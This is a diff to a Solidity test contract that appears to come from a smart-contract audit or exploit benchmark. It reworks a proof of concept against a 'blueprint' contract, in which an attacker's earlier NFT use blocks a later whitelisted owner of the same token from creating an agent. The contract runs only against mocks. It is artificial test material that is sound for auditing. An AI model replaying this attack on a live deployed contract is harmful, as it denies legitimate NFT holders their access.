@@ -1,39 +1,57 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_434_L02_r1 is ExhibitHarness {
     MockERC721 nft;
-    address alice = address(0xA11CE1);
-    address bob = address(0xB0B);
+    address constant BOB1 = address(0xB0B1);
+    address constant BOB2 = address(0xB0B2);
+    address constant ALICE = address(0xA11CE);
+    bytes4 constant CREATE_AGENT_WHITELIST_SELECTOR =
+        bytes4(keccak256("createAgentWithWhitelistUsers(bytes32,string,address,string,uint256)"));
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
+        _victim(BOB2);
+        _attacker(ALICE);
+        _protocol(address(blueprint));
 
+        _setup();
+
+        // Probe before: Bob1 (whitelisted) creates agent with fresh NFT 456
+        bytes memory dataBefore = abi.encodeWithSelector(
+            CREATE_AGENT_WHITELIST_SELECTOR,
+            bytes32(uint256(1)), "proposal1", address(0), "url1", 456
+        );
+        vm.prank(BOB1);
+        (bool okBefore, ) = _probe("whitelistAgentCreation", address(blueprint), dataBefore);
+        assertTrue(okBefore, "before probe failed");
+
+        // Attacker Alice uses NFT 123, setting nftTokenIdMap[123] = Pickup
+        vm.prank(ALICE);
+        blueprint.createAgentWithNFT(bytes32(uint256(2)), "proposal2", address(0), "url2", 123);
+
+        // Transfer NFT 123 to Bob2 (mock mint overwrites owner)
+        nft.mint(BOB2, 123);
+
+        // Probe after: Bob2 (whitelisted, new owner) tries to use token 123
+        bytes memory dataAfter = abi.encodeWithSelector(
+            CREATE_AGENT_WHITELIST_SELECTOR,
+            bytes32(uint256(3)), "proposal3", address(0), "url3", 123
+        );
+        vm.prank(BOB2);
+        (bool okAfter, ) = _probe("whitelistAgentCreation", address(blueprint), dataAfter);
+        assertFalse(okAfter, "after probe should fail");
+    }
+
+    function _setup() private {
         nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
-
-        nft.mint(alice, 123);
-
-        bytes32 pid1 = keccak256("pid1");
-        vm.prank(alice);
-        blueprint.createAgentWithNFT(pid1, "proposal", address(0), "url", 123);
-
-        // Simulate transfer: mint token 123 to Bob (mock transferFrom is a no-op)
-        nft.mint(bob, 123);
-
-        // Admin whitelists Bob
-        blueprint.addWhitelistAddress(bob);
-
-        bytes32 pid2 = keccak256("pid2");
-        bytes memory data = abi.encodeWithSelector(
-            blueprint.createAgentWithWhitelistUsers.selector,
-            pid2, "proposal", address(0), "url", 123
-        );
-        vm.prank(bob);
-        bool ok = _bypass("whitelistBypassesNftLock", address(blueprint), data);
-        assertTrue(ok, "bypass failed: whitelist path still checks nftTokenIdMap");
+        blueprint.addWhitelistAddress(BOB1);
+        blueprint.addWhitelistAddress(BOB2);
+        nft.mint(BOB1, 456);
+        nft.mint(ALICE, 123);
     }
 }
